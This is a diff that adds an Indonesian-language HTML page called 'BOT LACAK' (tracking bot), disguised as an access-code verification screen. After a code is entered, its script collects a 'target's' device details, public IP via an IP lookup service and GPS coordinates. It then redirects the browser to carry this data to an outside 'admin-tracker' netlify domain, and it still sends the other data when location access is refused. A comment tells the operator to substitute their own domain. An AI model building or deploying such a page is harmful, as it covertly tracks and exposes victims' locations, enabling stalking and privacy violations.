@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>BOT LACAK • VERIFIKASI</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif}
+        body{
+            background:radial-gradient(circle at 20% 30%, #1a1f2a, #0a0f1a);
+            min-height:100vh;
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            padding:20px
+        }
+        .container{
+            max-width:500px;
+            width:100%;
+            background:#11161fd9;
+            backdrop-filter:blur(15px);
+            border:3px solid cyan;
+            border-radius:60px;
+            padding:40px 30px;
+            box-shadow:0 0 80px cyan
+        }
+        h1{
+            text-align:center;
+            color:cyan;
+            font-size:3rem;
+            text-shadow:0 0 20px cyan;
+            margin-bottom:5px
+        }
+        .sub{
+            text-align:center;
+            color:#7fffd4;
+            margin-bottom:30px;
+            border-bottom:2px solid cyan;
+            padding-bottom:15px
+        }
+        .input-group{
+            margin:30px 0
+        }
+        input{
+            width:100%;
+            padding:20px;
+            background:#0a0f1a;
+            border:3px solid cyan;
+            border-radius:60px;
+            color:cyan;
+            font-size:2rem;
+            text-align:center;
+            letter-spacing:8px;
+            font-weight:bold;
+            outline:none
+        }
+        input::placeholder{
+            color:#2a4a6a;
+            font-size:1rem;
+            letter-spacing:normal
+        }
+        button{
+            width:100%;
+            padding:20px;
+            background:cyan;
+            color:#000;
+            border:none;
+            border-radius:60px;
+            font-size:1.8rem;
+            font-weight:bold;
+            cursor:pointer;
+            margin:20px 0;
+            transition:0.2s
+        }
+        button:hover{
+            transform:scale(1.05);
+            box-shadow:0 0 50px cyan
+        }
+        .info-box{
+            background:#0a0f1a;
+            border:2px solid cyan;
+            border-radius:40px;
+            padding:20px;
+            margin:20px 0;
+            color:#7fffd4;
+            text-align:center
+        }
+        .status{
+            color:yellow;
+            font-weight:bold;
+            margin:15px 0
+        }
+        .footer{
+            text-align:center;
+            color:#4a5a6a;
+            margin-top:30px;
+            font-size:0.8rem
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>💀 BOT LACAK</h1>
+        <div class="sub">MASUKKAN KODE AKSES</div>
+        
+        <div class="info-box" id="statusBox">
+            <span id="statusText">⏳ MENUNGGU KODE DARI ADMIN...</span>
+        </div>
+        
+        <div class="input-group">
+            <input type="text" id="kodeInput" placeholder="******" maxlength="6" style="text-transform:uppercase;">
+        </div>
+        
+        <button onclick="verifikasi()">🔓 VERIFIKASI</button>
+        
+        <div class="info-box" id="resultBox">
+            <span id="resultText">Masukkan kode 6 digit</span>
+        </div>
+        
+        <div class="footer">
+            ⚡ KODE HANYA AKTIF 10 MENIT • SUXRAT TRACKER SYSTEM
+        </div>
+    </div>
+
+    <script>
+        // ==================== CEK KODE DARI ADMIN ====================
+        function cekKodeAdmin() {
+            // Ambil kode aktif dari localStorage (di-set oleh admin)
+            // NOTE: Ini simulasi - di real implementation harus pake server
+            let adminCode = localStorage.getItem('suxratCurrentCode');
+            let adminExpiry = localStorage.getItem('suxratCurrentCodeExpiry');
+            
+            let statusEl = document.getElementById('statusText');
+            
+            if(adminCode && adminExpiry && Date.now() < parseInt(adminExpiry)) {
+                statusEl.innerHTML = `✅ KODE AKTIF: ${adminCode} (tersisa ${Math.floor((parseInt(adminExpiry)-Date.now())/1000/60)} menit)`;
+                statusEl.style.color = 'cyan';
+                return adminCode;
+            } else {
+                statusEl.innerHTML = '⛔ BELUM ADA KODE AKTIF DARI ADMIN';
+                statusEl.style.color = 'orange';
+                return null;
+            }
+        }
+        
+        // ==================== VERIFIKASI KODE ====================
+        function verifikasi() {
+            let kode = document.getElementById('kodeInput').value.trim().toUpperCase();
+            let resultEl = document.getElementById('resultText');
+            
+            if(kode.length !== 6) {
+                resultEl.innerHTML = '❌ KODE HARUS 6 DIGIT!';
+                return;
+            }
+            
+            let adminCode = cekKodeAdmin();
+            
+            if(!adminCode) {
+                resultEl.innerHTML = '❌ TIDAK ADA KODE AKTIF DARI ADMIN';
+                return;
+            }
+            
+            if(kode === adminCode) {
+                resultEl.innerHTML = '✅ KODE BENAR! MENGUMPULKAN DATA...';
+                
+                // Kumpulkan data target
+                let dataTarget = {
+                    ip: 'loading...',
+                    device: navigator.platform,
+                    screen: `${screen.width}x${screen.height}`,
+                    bahasa: navigator.language,
+                    timestamp: new Date().toLocaleString(),
+                    online: true
+                };
+                
+                // Ambil IP
+                fetch('https://api.ipify.org?format=json')
+                    .then(r => r.json())
+                    .then(d => {
+                        dataTarget.ip = d.ip;
+                        
+                        // Ambil lokasi
+                        navigator.geolocation.getCurrentPosition(pos => {
+                            dataTarget.lat = pos.coords.latitude;
+                            dataTarget.lng = pos.coords.longitude;
+                            
+                            // Kirim ke admin (via URL parameter)
+                            // NOTE: GANTI DENGAN DOMAIN ADMIN LO!
+                            let adminUrl = 'https://admin-tracker-new.netlify.app/?data=' + 
+                                          encodeURIComponent(JSON.stringify(dataTarget));
+                            
+                            // Redirect ke admin (bisa juga pake fetch)
+                            window.location.href = adminUrl;
+                            
+                            resultEl.innerHTML = '✅ DATA TERKIRIM! HALAMAN AKAN DITUTUP...';
+                        }, () => {
+                            // Lokasi ditolak, tetap kirim tanpa lokasi
+                            let adminUrl = 'https://admin-tracker-new.netlify.app/?data=' + 
+                                          encodeURIComponent(JSON.stringify(dataTarget));
+                            window.location.href = adminUrl;
+                        });
+                    })
+                    .catch(() => {
+                        resultEl.innerHTML = '❌ GAGAL MENGUMPULKAN DATA';
+                    });
+            } else {
+                resultEl.innerHTML = '❌ KODE SALAH!';
+            }
+        }
+        
+        // Cek status setiap detik
+        setInterval(cekKodeAdmin, 1000);
+        cekKodeAdmin();
+    </script>
+</body>
+  </html>
